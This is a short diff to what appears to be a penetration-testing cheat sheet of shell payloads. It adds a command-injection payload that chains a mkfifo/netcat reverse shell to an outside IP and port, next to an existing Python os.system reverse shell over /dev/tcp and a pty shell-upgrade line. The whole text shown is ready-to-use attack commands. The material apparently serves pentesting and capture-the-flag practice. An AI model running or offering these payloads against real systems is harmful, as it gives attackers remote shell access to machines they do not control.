@@ -116,6 +116,9 @@ echo "import os;os.system(\"bash -c 'bash -i >& /dev/tcp/10.9.2.12/4444 0>&1'\")
 # Upgrade a reverse Shell
 python -c 'import pty; pty.spawn("/bin/bash")'
 
+# Payload for Python Code injection Shell
+lol;rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.8.23.241 9001 >/tmp/f"
+
 ```
 
 ## Stabilizing Reverse Shells
